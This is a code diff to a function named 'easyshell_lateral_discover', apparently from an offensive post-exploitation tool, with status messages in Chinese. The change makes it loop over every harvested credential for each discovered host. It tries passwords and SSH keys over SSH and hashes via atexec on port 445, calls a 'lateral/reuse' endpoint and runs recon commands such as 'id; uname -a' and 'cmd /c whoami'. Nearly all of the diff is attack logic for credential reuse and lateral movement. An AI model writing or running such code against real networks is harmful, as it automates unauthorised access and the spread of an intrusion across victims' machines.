@@ -2010,30 +2010,39 @@ async def easyshell_lateral_discover(
     for h in hosts:
         hip = str(h.get("ip") or "")
         hports = set(int(p) for p in (h.get("ports") or []))
-        chosen = None
-        method = ""
+        tried = []
+        success_line = None
         if 22 in hports:
-            chosen = next((c for c in creds if str(c.get("cred_type") or "").lower() in ("password", "ssh_key")), None)
-            method = "ssh"
-        if chosen is None and 445 in hports:
-            chosen = next((c for c in creds if str(c.get("cred_type") or "").lower() == "hash"), None)
-            method = "atexec"
-        if not chosen:
+            for c in creds:
+                if str(c.get("cred_type") or "").lower() in ("password", "ssh_key"):
+                    tried.append((c, "ssh"))
+        if 445 in hports:
+            for c in creds:
+                if str(c.get("cred_type") or "").lower() == "hash":
+                    tried.append((c, "atexec"))
+        if not tried:
             lines.append(f"  {hip}: 未找到匹配凭据")
             continue
-        body = {
-            "credential_id": chosen.get("id"), "target": hip, "method": method,
-            "port": 22 if method == "ssh" else None,
-            "command": "id; uname -a; echo credential_reuse_ok" if method == "ssh" else "cmd /c whoami",
-            "timeout": 30,
-        }
-        try:
-            rr = await api.post("lateral/reuse", json_body=body, timeout=45.0)
-            d = rr.get("data") or {}
-            tail = str(d.get("output") or d.get("error") or rr.get("error") or rr.get("data") or "")[-600:]
-            lines.append(f"  {hip}: 凭据#{chosen.get('id')} {method} -> {'成功' if d.get('ok') else '失败'}  {tail.replace(chr(10), ' | ')}")
-        except Exception as exc:
-            lines.append(f"  {hip}: 复用异常 {exc}")
+        for chosen, method in tried:
+            body = {
+                "credential_id": chosen.get("id"), "target": hip, "method": method,
+                "port": 22 if method == "ssh" else None,
+                "command": "id; uname -a; echo credential_reuse_ok" if method == "ssh" else "cmd /c whoami",
+                "timeout": 30,
+            }
+            try:
+                rr = await api.post("lateral/reuse", json_body=body, timeout=45.0)
+                d = rr.get("data") or {}
+                tail = str(d.get("output") or d.get("error") or rr.get("error") or rr.get("data") or "")[-400:]
+                if d.get("ok"):
+                    success_line = f"  {hip}: 凭据#{chosen.get('id')}({chosen.get('username')}) {method} -> 成功  {tail.replace(chr(10), ' | ')}"
+                    break
+            except Exception as exc:
+                tail = f"异常 {exc}"
+        if success_line:
+            lines.append(success_line)
+        else:
+            lines.append(f"  {hip}: 尝试 {len(tried)} 条匹配凭据均未成功")
     return "\n".join(lines)
 
 
